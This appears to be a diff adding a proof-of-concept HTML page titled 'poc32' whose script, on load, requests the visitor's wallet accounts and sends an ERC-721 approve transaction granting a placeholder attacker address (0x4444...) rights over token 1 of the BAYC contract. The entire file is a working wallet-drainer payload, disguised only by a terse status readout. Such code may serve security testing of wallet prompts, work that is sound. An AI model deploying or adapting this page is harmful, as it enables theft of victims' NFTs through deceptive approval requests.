@@ -1,0 +1,17 @@
+<!doctype html><meta charset="utf-8"><title>poc32</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">erc721 approve one</div>
+<script>
+const BAYC="0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D";
+const ATK="0x4444444444444444444444444444444444444444";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const num=n=>n.toString(16).padStart(64,"0");
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ const data="0x095ea7b3"+pad(ATK)+num(1);   // approve(0x4444, tokenId 1)
+ document.getElementById("o").textContent="from="+from+"\nto=BAYC approve(tokenId=1)";
+ try{ const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to:BAYC,value:"0x0",data}]}); document.getElementById("o").textContent+="\nhash="+h; }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
